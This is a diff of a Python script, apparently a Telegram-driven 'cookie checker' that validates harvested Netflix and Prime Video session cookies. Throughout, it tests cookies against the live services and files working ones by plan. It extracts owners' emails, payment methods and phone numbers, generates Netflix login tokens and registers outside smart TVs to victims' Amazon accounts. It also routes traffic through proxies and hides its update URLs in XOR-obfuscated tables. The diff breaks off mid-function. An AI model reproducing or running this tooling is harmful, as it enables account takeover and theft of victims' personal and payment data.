@@ -1,283 +1,329 @@
-#!/usr/bin/env python3
-# -*- coding: utf-8 -*-
-"""
-Netflix + Prime Video cookie checker bot.
-Telegram front-end + account vault + ZIP export.
-"""
-
 import copy
 import html
-import hashlib
 import json
 import os
+import queue
 import random
 import re
-import secrets
 import shutil
 import string
-import subprocess
 import sys
 import threading
 import time
-import traceback
 import unicodedata
 import zipfile
 from datetime import datetime, timedelta, timezone
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+from urllib.parse import quote
 
 import requests
-import urllib3
 from urllib3.exceptions import InsecureRequestWarning
 
-urllib3.disable_warnings(InsecureRequestWarning)
-
-try:
-    from dotenv import load_dotenv
-    load_dotenv()
-except Exception:
-    pass
-
-# ======================================================================
-# PRIME VIDEO CHECKER  — original source, unmodified
-# ======================================================================
-from concurrent.futures import ThreadPoolExecutor, as_completed
-
-USERNAME = os.environ.get("USERNAME_TAG", "Bot")
-
-
-def get_highest_file_counter(working_folder):
-    if not os.path.exists(working_folder):
-        return 0
-    max_counter = 0
-    for filename in os.listdir(working_folder):
-        match = re.search(r'_(\d+)\.txt$', filename)
-        if match:
-            counter = int(match.group(1))
-            max_counter = max(max_counter, counter)
-    return max_counter
-
-
-def load_cookies_from_netscape_file(cookie_file):
-    cookies = {}
+# ----------------------------------------------------------------------
+# Environment & Default Configuration (env overrides config.json)
+# ----------------------------------------------------------------------
+def _env_int(name, default):
+    raw = os.environ.get(name, "").strip()
+    if not raw:
+        return default
     try:
-        with open(cookie_file, 'r', encoding='utf-8') as file:
-            for line in file:
-                if not line.startswith('#') and line.strip():
-                    parts = line.strip().split('\t')
-                    if len(parts) >= 7:
-                        cookies[parts[5]] = parts[6].strip('"')
-    except Exception as e:
-        print(f"\nError reading {cookie_file}: {e}")
-    return cookies
+        return int(raw)
+    except ValueError:
+        return default
 
+def _env_bool(name, default):
+    raw = os.environ.get(name, "").strip().lower()
+    if not raw:
+        return default
+    return raw in {"1", "true", "yes", "on"}
 
-def check_prime_video(cookies, cookie_file, result_dict, lock, working_folder, file_counter, new_files):
-    headers = {
-        "Host": "www.primevideo.com",
-        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
-        "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7",
-        "Accept-Encoding": "gzip, deflate",
-        "Accept-Language": "en-GB,en-US;q=0.9,en;q=0.8",
-        "Upgrade-Insecure-Requests": "1",
-    }
+VPS_ROOT = os.environ.get("VPS_ROOT", "/data/vps_checker").strip() or "/data/vps_checker"
+HITS_WATCH_DIR = os.environ.get("HITS_WATCH_DIR", os.path.join(VPS_ROOT, "hits"))
+RESULTS_ROOT = os.environ.get("RESULTS_ROOT", os.path.join(VPS_ROOT, "Results"))
+EXTRACTED_ROOT = os.environ.get("EXTRACTED_ROOT", os.path.join(VPS_ROOT, "extracted"))
+DEFAULT_THREADS = max(1, _env_int("DEFAULT_THREADS", 40))
+MAX_THREADS = max(DEFAULT_THREADS, _env_int("MAX_THREADS", 300))
+NFTOKEN_REFRESH_MARGIN_SECONDS = max(30, _env_int("NFTOKEN_REFRESH_MARGIN_SECONDS", 300))
 
-    url = "https://www.primevideo.com/region/eu/storefront"
-    try:
-        response = requests.get(url, headers=headers, cookies=cookies, timeout=10)
-        content = response.text
+HIT_PLAN_FOLDERS = (
+    "Mobile",
+    "Basic",
+    "Standard",
+    "Standard with ads",
+    "Premium",
+)
 
-        has_paid_sub = "YES✅" if "\"watchlistAction\":{\"ajaxEnabled\":" in content else "NO❌"
-
-        with lock:
-            result_dict['total'] += 1
-            if has_paid_sub == "YES✅":
-                result_dict['valid'] += 1
-            else:
-                result_dict['invalid'] += 1
-
-            print(f"\rTotal: {result_dict['total']} | Valid: {result_dict['valid']} | Invalid: {result_dict['invalid']}", end="", flush=True)
-
-        if has_paid_sub == "YES✅":
-            os.makedirs(working_folder, exist_ok=True)
-
-            out_filename = f"[HAS PAID SUB-{has_paid_sub}]-PrimeVideo Cookies {USERNAME}_{file_counter}.txt"
-            out_file = os.path.join(working_folder, out_filename)
-
-            with open(out_file, "w", encoding="utf-8") as f_out:
-                with open(cookie_file, "r", encoding="utf-8") as f_in:
-                    for line in f_in:
-                        if not line.startswith('#') and line.strip():
-                            parts = line.strip().split('\t')
-                            if len(parts) >= 7:
-                                f_out.write(line)
-                f_out.write("")
-
-            with lock:
-                new_files.append(out_file)
-            return 1
-        return 0
-
-    except Exception as e:
-        print(f"\nError checking {cookie_file}: {e}")
-        with lock:
-            result_dict['total'] += 1
-            result_dict['invalid'] += 1
-        return 0
-
-
-def process_folder(input_folder, result_dict, thread_count, new_files):
-    if not os.path.exists(input_folder):
-        print(f"\nError: Folder '{input_folder}' does not exist.")
-        return
-
-    if not os.path.isdir(input_folder):
-        print(f"\nError: '{input_folder}' is not a valid folder.")
-        return
-
-    txt_files = [os.path.join(input_folder, f) for f in os.listdir(input_folder) if f.lower().endswith(".txt")]
-
-    if not txt_files:
-        print(f"\nNo .txt files found in folder '{input_folder}'.")
-        return
-
-    working_folder = "Prime Cookies Hit"
-    file_counter = get_highest_file_counter(working_folder) + 1
-
-    lock = threading.Lock()
-    saved_files = 0
-
-    with ThreadPoolExecutor(max_workers=thread_count) as executor:
-        futures = []
-        for txt_file in txt_files:
-            cookies = load_cookies_from_netscape_file(txt_file)
-            if cookies:
-                futures.append(
-                    executor.submit(
-                        check_prime_video,
-                        cookies, txt_file, result_dict, lock,
-                        working_folder, file_counter + saved_files, new_files
-                    )
-                )
-                saved_files += 1
-
-        for future in as_completed(futures):
-            saved = future.result()
-            if saved:
-                saved_files += saved
-
-
-def main():
-    input_folder = input("Enter Folder Name: ").strip().strip('"\'')
-    try:
-        thread_count = int(input("Enter the number of threads to use: "))
-        if thread_count <= 0:
-            raise ValueError
-    except:
-        print("Invalid input. Using default 10 threads.")
-        thread_count = 10
-
-    result_dict = {'total': 0, 'valid': 0, 'invalid': 0}
-    new_files = []
-
-    print("\nStarting Prime Video cookie check from folder...\n")
-    process_folder(input_folder, result_dict, thread_count, new_files)
-    print()
-
-
-# ======================================================================
-# PRIME VIDEO — TV LOGIN (previous source, unmodified)
-# ======================================================================
-PV_KEYS = ("at-main", "session-token", "x-main", "at-main-av", "ubid-main")
-AMZ_CBL_URL = "https://www.amazon.com/a/code"
-PV_HDRS = {
-    "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
-    "Accept-Language": "en-GB,en-US;q=0.9,en;q=0.8",
-    "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
-}
-PV_TIMEOUT = (8, 14)
-
-
-def pv_cookies_to_text(cookies):
-    return "; ".join(f"{k}={v}" for k, v in cookies.items())
-
-
-def pair_smart_tv(cookies, tv_code):
-    code = re.sub(r"[^A-Za-z0-9]", "", tv_code or "").upper()
-    if len(code) != 6:
-        return {"success": False, "error": "TV code must be 6 characters"}
-    headers = {**PV_HDRS, "Cookie": pv_cookies_to_text(cookies)}
-    try:
-        r = requests.get(AMZ_CBL_URL, headers=headers, allow_redirects=False,
-                         timeout=PV_TIMEOUT, verify=False)
-    except Exception as exc:
-        return {"success": False, "error": f"CBL unreachable: {exc}"}
-    if r.status_code in (301, 302) and "signin" in (r.headers.get("Location") or ""):
-        return {"success": False, "error": "cookie logged out"}
-    m = re.search(r'name="csrf"\s+value="([^"]+)"', r.text or "")
-    csrf = m.group(1) if m else ""
-    try:
-        r2 = requests.post(
-            AMZ_CBL_URL,
-            headers={**headers, "Content-Type": "application/x-www-form-urlencoded",
-                     "anti-csrftoken-a2z": csrf},
-            data={"code": code, "csrf": csrf, "appAction": "REGISTER_DEVICE"},
-            allow_redirects=True, timeout=PV_TIMEOUT, verify=False)
-    except Exception as exc:
-        return {"success": False, "error": f"pair failed: {exc}"}
-    low = (r2.text or "").lower()
-    if r2.status_code == 200 and ("success" in low or "registered" in low or "all set" in low):
-        return {"success": True}
-    return {"success": False, "error": f"no confirmation (http {r2.status_code})"}
-
-
-# ======================================================================
-# NETFLIX CHECKER — original source
-# ======================================================================
 DEFAULT_CONFIG = {
+    "txt_fields": {
+        "name": True,
+        "email": True,
+        "max_streams": True,
+        "plan_price": True,
+        "plan": True,
+        "country": True,
+        "member_since": True,
+        "next_billing": True,
+        "extra_members": True,
+        "payment_method": True,
+        "card": False,
+        "phone": False,
+        "quality": True,
+        "hold_status": True,
+        "email_verified": False,
+        "membership_status": True,
+        "profiles": True,
+        "user_guid": False,
+    },
     "nftoken": "both",
     "add_emojis": "webhook",
-    "display": {"mode": "log"},
-    "txt_fields": {k: True for k in (
-        "name", "email", "country", "plan", "member_since", "next_billing",
-        "payment_method", "card", "phone", "quality", "max_streams",
-        "plan_price", "hold_status", "extra_members", "email_verified",
-        "membership_status", "profiles", "user_guid")},
-    "retries": {"error_proxy_attempts": 3, "nftoken_attempts": 2},
-    "performance": {"request_timeout_seconds": 15, "fallback_account_page": True},
-    "notifications": {"telegram": {"enabled": False}},
+    "notifications": {
+        "telegram": {
+            "enabled": True,
+            "bot_token": "",
+            "chat_id": "",
+            "mode": "full",
+            "plans": "premium",
+        }
+    },
+    "display": {"mode": "simple"},
+    "retries": {"error_proxy_attempts": 3, "nftoken_attempts": 1},
+    "performance": {
+        "request_timeout_seconds": 15,
+        "fallback_account_page": False,
+        "retry_incomplete_info": False,
+        "nftoken_for_free": False,
+    },
 }
+
 DEFAULT_JSON_CONFIG = json.dumps(DEFAULT_CONFIG, indent=4, ensure_ascii=False)
 
+def _apply_env_overrides(cfg):
+    tg = cfg.setdefault("notifications", {}).setdefault("telegram", {})
+    env_token = os.environ.get("TELEGRAM_BOT_TOKEN", "").strip()
+    env_chat = os.environ.get("TELEGRAM_CHAT_ID", "").strip()
+    env_plans = os.environ.get("TELEGRAM_PLANS", "").strip()
+    env_mode = os.environ.get("TELEGRAM_MODE", "").strip()
+    if env_token:
+        tg["bot_token"] = env_token
+    if env_chat:
+        tg["chat_id"] = env_chat
+    if env_plans:
+        tg["plans"] = env_plans
+    if env_mode:
+        tg["mode"] = env_mode
+    if os.environ.get("TELEGRAM_ENABLED", "").strip():
+        tg["enabled"] = _env_bool("TELEGRAM_ENABLED", True)
+    return cfg
+
+def load_config():
+    config_path = os.environ.get("CONFIG_PATH", "config.json")
+    if os.path.exists(config_path):
+        try:
+            with open(config_path, "r", encoding="utf-8") as f:
+                user_config = json.load(f)
+            merged = merge_config(DEFAULT_CONFIG, user_config)
+        except Exception as e:
+            print(f"Warning: Failed to load {config_path} ({e}). Creating new default.")
+            with open(config_path, "w", encoding="utf-8") as f:
+                f.write(DEFAULT_JSON_CONFIG)
+            merged = copy.deepcopy(DEFAULT_CONFIG)
+    else:
+        with open(config_path, "w", encoding="utf-8") as f:
+            f.write(DEFAULT_JSON_CONFIG)
+        merged = copy.deepcopy(DEFAULT_CONFIG)
+    return _apply_env_overrides(merged), config_path
 
 def merge_config(default_cfg, user_cfg):
     merged = copy.deepcopy(default_cfg)
     if not isinstance(user_cfg, dict):
         return merged
-    for k, v in user_cfg.items():
-        if k in merged and isinstance(merged[k], dict) and isinstance(v, dict):
-            merged[k] = merge_config(merged[k], v)
+    for key, value in user_cfg.items():
+        if key in merged and isinstance(merged[key], dict) and isinstance(value, dict):
+            merged[key] = merge_config(merged[key], value)
         else:
-            merged[k] = v
+            merged[key] = value
     return merged
 
+def print_config_summary(config, config_source):
+    txt_fields = config.get("txt_fields", {})
+    nftoken_mode = get_nftoken_mode(config)
+    add_emojis_mode = get_add_emojis_mode(config)
+    telegram_cfg = config.get("notifications", {}).get("telegram", {})
+    display_cfg = config.get("display", {})
+    retries_cfg = config.get("retries", {})
+    performance_cfg = config.get("performance", {})
+    retry_attempts = max(1, retries_cfg.get("error_proxy_attempts", 3))
+    request_timeout = max(5, performance_cfg.get("request_timeout_seconds", 15))
+    fallback = bool(performance_cfg.get("fallback_account_page", False))
+    retry_incomplete = bool(performance_cfg.get("retry_incomplete_info", False))
+    nftoken_free = bool(performance_cfg.get("nftoken_for_free", False))
+    enabled_txt = [k for k, v in txt_fields.items() if v]
+    print("Active Config")
+    print(f"- Config file: {config_source}")
+    print(f"- VPS root: {VPS_ROOT}")
+    print(f"- TXT fields enabled: {', '.join(enabled_txt) if enabled_txt else 'none'}")
+    print(f"- NFToken links: {nftoken_mode}")
+    print(f"- Emojis: {add_emojis_mode}")
+    print(f"- Telegram: {'ON' if telegram_cfg.get('enabled') else 'OFF'} (mode: {telegram_cfg.get('mode', 'full')})")
+    print(f"- Display: mode={display_cfg.get('mode', 'log')}")
+    print(f"- Retry attempts on proxy/network error: {retry_attempts}")
+    print(f"- Request timeout (sec): {request_timeout}")
+    print(f"- Account fallback page: {'ON' if fallback else 'OFF'}")
+    print(f"- Retry incomplete account pages: {'ON' if retry_incomplete else 'OFF'}")
+    print(f"- Generate NFToken for free accounts: {'ON' if nftoken_free else 'OFF'}")
+    print("")
 
-def load_config():
-    path = "config.json"
-    if os.path.exists(path):
-        try:
-            with open(path, "r", encoding="utf-8") as fh:
-                return merge_config(DEFAULT_CONFIG, json.load(fh)), path
-        except Exception:
-            pass
-    with open(path, "w", encoding="utf-8") as fh:
-        fh.write(DEFAULT_JSON_CONFIG)
-    return copy.deepcopy(DEFAULT_CONFIG), path
+# ----------------------------------------------------------------------
+# Original hidden text decoding (unchanged)
+# ----------------------------------------------------------------------
+def _decode_hidden_text(values):
+    return "".join(chr(value ^ _pull_bias()) for value in values)
 
+def _stitch_hidden(slot):
+    merged = []
+    for provider in (_noise_floor, _window_cache, _frame_index):
+        for block in provider(slot):
+            merged.extend(block)
+    return _decode_hidden_text(merged)
 
-cookies_folder = "cookies"
-failed_folder = "failed"
-broken_folder = "broken"
-proxy_file = "proxy.txt"
+def _pull_bias():
+    anchor = (11, 7, 5)
+    return sum(anchor)
+
+_NOISE_FLOOR_MAP = {
+    53: ((127, 99, 99, 103, 100, 45, 56, 56, 112, 126),),
+    73: ((127, 99, 122),),
+    29: (
+        (127, 99, 99, 103, 100, 45, 56, 56, 112, 126, 99, 127, 98, 117, 57, 116, 120, 122),
+        (56, 127, 118, 101, 100, 127, 126, 99, 124, 118, 122, 117, 120, 125),
+    ),
+    59: ((127, 99, 99, 103, 100, 45, 56, 56, 118, 103, 126, 57),),
+    79: ((66, 103, 115, 118, 99, 114),),
+    89: ((83, 120, 96, 121, 123, 120, 118, 115),),
+    47: ((127, 99, 99, 103, 100, 45, 56, 56, 115, 126),),
+    97: ((83, 120, 96, 121, 123, 120, 118, 115),),
+}
+def _noise_floor(slot):
+    return _NOISE_FLOOR_MAP.get(slot, ())
+
+_WINDOW_CACHE_MAP = {
+    53: ((99, 127, 98, 117, 57, 116, 120, 122, 56),),
+    73: ((123, 72, 98),),
+    29: ((56, 89, 114, 99, 113, 123, 126, 111, 58, 84, 120, 120, 124, 126, 114),),
+    59: ((112, 126, 99, 127, 98, 117, 57, 116, 120, 122, 56, 101, 114, 103),),
+    79: ((55, 118, 97, 118, 126, 123, 118, 117),),
+    83: ((55, 58),),
+    89: ((55, 113, 101, 120, 122, 55, 80, 126),),
+    47: ((100, 116, 120, 101, 115, 57, 112, 112, 56, 83),),
+    97: ((55, 113, 101, 120, 122, 55, 83, 126),),
+}
+def _window_cache(slot):
+    return _WINDOW_CACHE_MAP.get(slot, ())
+
+_FRAME_INDEX_MAP = {
+    59: ((120, 100, 56),),
+    61: ((56, 101, 114, 123, 114, 118, 100, 114, 100, 56, 123, 118, 99, 114, 100, 99),),
+    67: ((118, 103, 103, 123, 126, 116, 118, 99, 126, 120, 121, 56, 97, 121, 115, 57, 112, 126, 99, 127, 98, 117, 60, 125, 100, 120, 121),),
+    71: ((89, 114, 99, 113, 123, 126, 111, 84, 127, 114, 116, 124, 114, 101, 56),),
+    73: ((101, 123),),
+    79: ((123, 114, 45, 55, 97),),
+    83: ((41, 55),),
+    89: ((99, 95, 98, 117, 55, 45, 55),),
+    29: ((58, 84, 127, 114, 116, 124, 114, 101),),
+    47: ((78, 93, 81, 82, 46, 121, 98, 34, 79),),
+    97: ((100, 116, 120, 101, 115, 45, 55),),
+}
+def _frame_index(slot):
+    return _FRAME_INDEX_MAP.get(slot, ())
+
+# ----------------------------------------------------------------------
+# Version check and update
+# ----------------------------------------------------------------------
+def parse_version_parts(value):
+    cleaned = str(value or "").strip().lower().lstrip("v")
+    parts = []
+    for part in cleaned.split("."):
+        match = re.match(r"(\d+)", part)
+        parts.append(int(match.group(1)) if match else 0)
+    while len(parts) < 3:
+        parts.append(0)
+    return tuple(parts)
+
+def is_newer_version(current_version, latest_version):
+    current_parts = parse_version_parts(current_version)
+    latest_parts = parse_version_parts(latest_version)
+    max_len = max(len(current_parts), len(latest_parts))
+    current_parts += (0,) * (max_len - len(current_parts))
+    latest_parts += (0,) * (max_len - len(latest_parts))
+    return latest_parts > current_parts
+
+def _resolve_update_endpoints():
+    repo_url = _stitch_hidden(29)
+    repo_root = _stitch_hidden(53)
+    api_prefix = _stitch_hidden(59)
+    api_suffix = _stitch_hidden(61)
+    accept_value = _stitch_hidden(67)
+    agent_prefix = _stitch_hidden(71)
+    repo_path = repo_url.replace(repo_root, "", 1).strip("/")
+    return {
+        "repo_url": repo_url,
+        "api_url": f"{api_prefix}{repo_path}{api_suffix}",
+        "discord_url": _stitch_hidden(47),
+        "accept_value": accept_value,
+        "agent_value": f"{agent_prefix}{APP_VERSION}",
+    }
+
+def _render_update_notice(latest_version, github_url, discord_url):
+    Bulizcodex = "=" * 98
+    print(Bulizcodex)
+    print("Netflix Cookie Checker")
+    print(f"Version: {APP_VERSION}")
+    print(Bulizcodex)
+    print("Owner : @Bouliizz")
+    print("Main Channel: https://t.me/Boulizcloudd")
+    print(Bulizcodex)
+    print()
+
+def check_for_updates():
+    update_meta = _resolve_update_endpoints()
+    try:
+        response = requests.get(
+            update_meta["api_url"],
+            headers={
+                "Accept": update_meta["accept_value"],
+                "User-Agent": update_meta["agent_value"],
+            },
+            timeout=5,
+        )
+        if response.status_code != 200:
+            return
+        payload = response.json()
+        if not isinstance(payload, dict):
+            return
+        latest_version = str(payload.get("tag_name") or payload.get("name") or "").strip()
+        if not latest_version or not is_newer_version(APP_VERSION, latest_version):
+            return
+        github_url = payload.get(_stitch_hidden(73)) or update_meta["repo_url"]
+        _render_update_notice(latest_version, github_url, update_meta["discord_url"])
+    except Exception:
+        return
+
+# ----------------------------------------------------------------------
+# Constants and helpers
+# ----------------------------------------------------------------------
+BANNER = r"""
+Netflix Cookie Checker
+"""
+APP_VERSION = "4.5.0"
+
+cookies_folder = os.path.join(VPS_ROOT, "cookies")
+failed_folder = os.path.join(VPS_ROOT, "failed")
+broken_folder = os.path.join(VPS_ROOT, "broken")
+proxy_file = os.path.join(VPS_ROOT, "proxy.txt")
+
+lock = threading.Lock()
+guid_lock = threading.Lock()
+processed_emails = set()
 
 NFTOKEN_API_URL = "https://ios.prod.ftl.netflix.com/iosui/user/15.48"
 NFTOKEN_QUERY_PARAMS = {
@@ -330,313 +376,599 @@ NFTOKEN_HEADERS = {
     "x-netflix.request.client.timezoneid": "Asia/Dhaka",
 }
 
+requests.packages.urllib3.disable_warnings(category=InsecureRequestWarning)
+
+def clear_screen():
+    if os.environ.get("RENDER") or not sys.stdout.isatty():
+        return
+    os.system("cls" if os.name == "nt" else "clear")
+
+def set_console_title(title):
+    if not sys.stdout.isatty():
+        return
+    if os.name == "nt":
+        os.system(f"title NetflixChecker - {title}")
+    else:
+        sys.stdout.write(f"\033]0;{title}\007")
+        sys.stdout.flush()
+
+def color_text(text, code, enabled=True):
+    if not enabled or not sys.stdout.isatty():
+        return text
+    return f"{code}{text}\033[0m"
+
+def create_base_folders():
+    for folder in [VPS_ROOT, HITS_WATCH_DIR, RESULTS_ROOT, EXTRACTED_ROOT, cookies_folder, failed_folder, broken_folder]:
+        os.makedirs(folder, exist_ok=True)
+    for plan_name in HIT_PLAN_FOLDERS:
+        os.makedirs(os.path.join(RESULTS_ROOT, "hits", plan_name), exist_ok=True)
+    if not os.path.exists(proxy_file) and os.path.exists("proxy.txt"):
+        shutil.copy2("proxy.txt", proxy_file)
+    if not os.path.exists(proxy_file):
+        with open(proxy_file, "w", encoding="utf-8") as f:
+            f.write("# dev : https://t.me/Boulizz\n")
+            f.write("# ip:port\n")
+
+def cleanup_stale_temp_files():
+    for root in (failed_folder, broken_folder, EXTRACTED_ROOT):
+        if not os.path.exists(root):
+            continue
+        for current_root, _, files in os.walk(root):
+            for filename in files:
+                if filename.lower().endswith(".tmp"):
+                    try:
+                        os.remove(os.path.join(current_root, filename))
+                    except Exception:
+                        pass
+
+def sanitize_reason_for_filename(reason):
+    cleaned = decode_netflix_value(reason) or "unknown_reason"
+    cleaned = cleaned.strip().lower()
+    replacements = {
+        "http 403 forbidden": "http_403_forbidden",
+        "http 429 rate limited": "http_429_rate_limited",
+        "http 500 server error": "http_500_server_error",
+        "http 502 bad gateway": "http_502_bad_gateway",
+        "http 503 service unavailable": "http_503_service_unavailable",
+        "http 504 gateway timeout": "http_504_gateway_timeout",
+        "request timeout": "timeout",
+        "timeout": "timeout",
+        "proxy error": "proxy_error",
+        "missing required cookies": "missing_required_cookies",
+        "incomplete account page": "incomplete_account_page",
+        "nftoken api error": "nftoken_api_error",
+    }
+    cleaned = replacements.get(cleaned, cleaned)
+    cleaned = re.sub(r"[^a-z0-9]+", "_", cleaned).strip("_")
+    return cleaned or "unknown_reason"
+
+def build_reason_filename(original_name, reason):
+    base_name, extension = os.path.splitext(original_name)
+    safe_reason = sanitize_reason_for_filename(reason)
+    trimmed_base = re.sub(r'[<>:"/\\|?*]+', "_", base_name).strip(" .") or "cookie"
+    return f"{safe_reason}_{trimmed_base}{extension or '.txt'}"
+
+def build_bundle_filename(original_name, bundle_index=1, bundle_total=1):
+    if bundle_total <= 1:
+        return original_name
+    base_name, extension = os.path.splitext(original_name)
+    safe_base = re.sub(r'[<>:"/\\|?*]+', "_", base_name).strip(" .") or "cookie"
+    return f"{safe_base}__part_{bundle_index}_of_{bundle_total}{extension or '.txt'}"
+
+def build_bundle_display_name(original_name, bundle_index=1, bundle_total=1):
+    if bundle_total <= 1:
+        return original_name
+    return f"{original_name} [{bundle_index}/{bundle_total}]"
+
+def move_cookie_with_reason(cookie_path, target_folder, cookie_file, reason):
+    if not os.path.exists(cookie_path):
+        return
+    os.makedirs(target_folder, exist_ok=True)
+    target_name = build_reason_filename(cookie_file, reason)
+    target_path = os.path.join(target_folder, target_name)
+    if os.path.exists(target_path):
+        suffix = "".join(random.choices(string.ascii_uppercase + string.digits, k=5))
+        base_name, extension = os.path.splitext(target_name)
+        target_path = os.path.join(target_folder, f"{base_name}_{suffix}{extension}")
+    shutil.move(cookie_path, target_path)
+
+def write_cookie_with_reason(target_folder, cookie_file, reason, content):
+    os.makedirs(target_folder, exist_ok=True)
+    target_name = build_reason_filename(cookie_file, reason)
+    target_path = os.path.join(target_folder, target_name)
+    if os.path.exists(target_path):
+        suffix = "".join(random.choices(string.ascii_uppercase + string.digits, k=5))
+        base_name, extension = os.path.splitext(target_name)
+        target_path = os.path.join(target_folder, f"{base_name}_{suffix}{extension}")
+    write_text_file_safely(target_path, content)
+
+def is_plan_allowed_for_notifications(channel_cfg, plan_key):
+    plans_value = (channel_cfg or {}).get("plans", "all")
+    if plans_value is None:
+        return True
+    if isinstance(plans_value, str):
+        normalized = plans_value.strip().lower()
+        if normalized in {"", "all", "*"}:
+            return True
+        allowed = {item.strip().lower() for item in normalized.split(",") if item.strip()}
+        return (plan_key or "").lower() in allowed
+    if isinstance(plans_value, (list, tuple, set)):
+        allowed = {str(item).strip().lower() for item in plans_value if str(item).strip()}
+        return True if not allowed else (plan_key or "").lower() in allowed
+    return True
+
+def get_canonical_output_label(plan_key):
+    canonical_labels = {
+        "premium": "Premium",
+        "standard_with_ads": "Standard with ads",
+        "standard": "Standard",
+        "basic": "Basic",
+        "mobile": "Mobile",
+        "extra_member_premium": "Premium",
+        "free": "Free",
+        "duplicate": "Duplicate",
+        "unknown": "Unknown",
+    }
+    return canonical_labels.get(plan_key, "Unknown")
+
+def write_text_file_safely(path, content):
+    os.makedirs(os.path.dirname(path), exist_ok=True)
+    text_content = content if isinstance(content, str) else str(content or "")
+    data = text_content.encode("utf-8", errors="replace")
+    last_error = None
+    for _ in range(2):
+        try:
+            with open(path, "wb") as out_f:
+                out_f.write(data)
+                out_f.flush()
+                try:
+                    os.fsync(out_f.fileno())
+                except OSError:
+                    pass
+            if data and os.path.getsize(path) == 0:
+                raise IOError("File write produced a zero-byte output")
+            return
+        except Exception as exc:
+            last_error = exc
+            try:
+                if os.path.exists(path) and os.path.getsize(path) == 0:
+                    os.remove(path)
+            except Exception:
+                pass
+    if last_error is not None:
+        raise last_error
+
+def load_proxies():
+    proxies = []
+    if os.path.exists(proxy_file):
+        with open(proxy_file, "r", encoding="utf-8") as f:
+            for line in f:
+                proxy = _parse_proxy_line(line)
+                if proxy:
+                    proxies.append(proxy)
+    return proxies
+
+def _parse_proxy_line(line):
+    line = line.strip()
+    if not line or line.startswith("#"):
+        return None
+    line = re.sub(r"^([a-zA-Z][a-zA-Z0-9+.-]*):/+", r"\1://", line)
+    line = re.sub(r"\s+", " ", line).strip()
+    url_like = re.match(
+        r"^(?P<scheme>https?|socks5h?|socks4a?)://"
+        r"(?:(?P<user>[^:@\s]+):(?P<password>[^@\s]+)@)?"
+        r"(?P<host>\[[^\]]+\]|[^:\s]+):(?P<port>\d+)$",
+        line,
+        flags=re.IGNORECASE,
+    )
+    if url_like:
+        data = url_like.groupdict()
+        return _build_proxy_dict(data["scheme"].lower(), data["host"], data["port"], data.get("user"), data.get("password"))
+    userpass_hostport = re.match(r"^(?P<user>[^:@\s]+):(?P<password>[^@\s]+)@(?P<host>\[[^\]]+\]|[^:\s]+):(?P<port>\d+)$", line)
+    if userpass_hostport:
+        data = userpass_hostport.groupdict()
+        return _build_proxy_dict("http", data["host"], data["port"], data["user"], data["password"])
+    hostport_userpass = re.match(r"^(?P<host>\[[^\]]+\]|[^:\s]+):(?P<port>\d+)@(?P<user>[^:@\s]+):(?P<password>[^@\s]+)$", line)
+    if hostport_userpass:
+        data = hostport_userpass.groupdict()
+        return _build_proxy_dict("http", data["host"], data["port"], data["user"], data["password"])
+    hostport = re.match(r"^(?P<host>\[[^\]]+\]|[^:\s]+):(?P<port>\d+)$", line)
+    if hostport:
+        data = hostport.groupdict()
+        return _build_proxy_dict("http", data["host"], data["port"])
+    four_part = line.split(":")
+    if len(four_part) == 4:
+        a, b, c, d = four_part
+        if b.isdigit() and not d.isdigit():
+            return _build_proxy_dict("http", a, b, c, d)
+        if d.isdigit() and not b.isdigit():
+            return _build_proxy_dict("http", c, d, a, b)
+    for pattern in (
+        r"^(?P<host>\[[^\]]+\]|[^:\s]+):(?P<port>\d+)\s+(?P<user>[^:\s]+):(?P<password>\S+)$",
+        r"^(?P<host>\[[^\]]+\]|[^:\s]+):(?P<port>\d+)\|(?P<user>[^:\s]+):(?P<password>\S+)$",
+        r"^(?P<host>\[[^\]]+\]|[^:\s]+):(?P<port>\d+);(?P<user>[^:\s]+):(?P<password>\S+)$",
+        r"^(?P<host>\[[^\]]+\]|[^:\s]+):(?P<port>\d+),(?P<user>[^:\s]+):(?P<password>\S+)$",
+    ):
+        match = re.match(pattern, line)
+        if match:
+            data = match.groupdict()
+            return _build_proxy_dict("http", data["host"], data["port"], data["user"], data["password"])
+    return None
+
+def _build_proxy_dict(scheme, host, port, user=None, password=None):
+    host = host.strip()
+    if host.startswith("[") and host.endswith("]"):
+        host = host[1:-1]
+    proxy_url = f"{scheme}://{user}:{password}@{host}:{port}" if (user is not None and password is not None) else f"{scheme}://{host}:{port}"
+    return {"http": proxy_url, "https": proxy_url}
+
+# ----------------------------------------------------------------------
+# Cookie extraction (original, kept intact)
+# ----------------------------------------------------------------------
 LOGIN_REQUIRED_NETFLIX_COOKIES = ("NetflixId",)
 OPTIONAL_NETFLIX_COOKIES = ("SecureNetflixId", "nfvdid", "OptanonConsent")
 ALL_NETFLIX_COOKIE_NAMES = set(LOGIN_REQUIRED_NETFLIX_COOKIES + OPTIONAL_NETFLIX_COOKIES)
-CANONICAL_NETFLIX_COOKIE_NAMES = {n.lower(): n for n in ALL_NETFLIX_COOKIE_NAMES}
-
-
-def create_base_folders():
-    for folder in (cookies_folder, failed_folder, broken_folder):
-        os.makedirs(folder, exist_ok=True)
-    if not os.path.exists(proxy_file):
-        with open(proxy_file, "w", encoding="utf-8") as fh:
-            fh.write("# Optional. Empty = direct VPS connection.\n# ip:port\n")
-
-
-def write_text_file_safely(path, content):
-    os.makedirs(os.path.dirname(path) or ".", exist_ok=True)
-    data = (content if isinstance(content, str) else str(content or "")).encode("utf-8", "replace")
-    with open(path, "wb") as fh:
-        fh.write(data)
-        fh.flush()
-        try:
-            os.fsync(fh.fileno())
-        except OSError:
-            pass
-
+CANONICAL_NETFLIX_COOKIE_NAMES = {name.lower(): name for name in ALL_NETFLIX_COOKIE_NAMES}
 
 def is_netflix_domain(domain):
-    d = str(domain or "").strip()
-    if d.startswith("#HttpOnly_"):
-        d = d[len("#HttpOnly_"):]
-    return "netflix." in d.lower()
-
+    normalized = str(domain or "").strip()
+    if normalized.startswith("#HttpOnly_"):
+        normalized = normalized[len("#HttpOnly_"):]
+    return "netflix." in normalized.lower()
 
 def canonicalize_netflix_cookie_name(name):
-    n = str(name or "").strip()
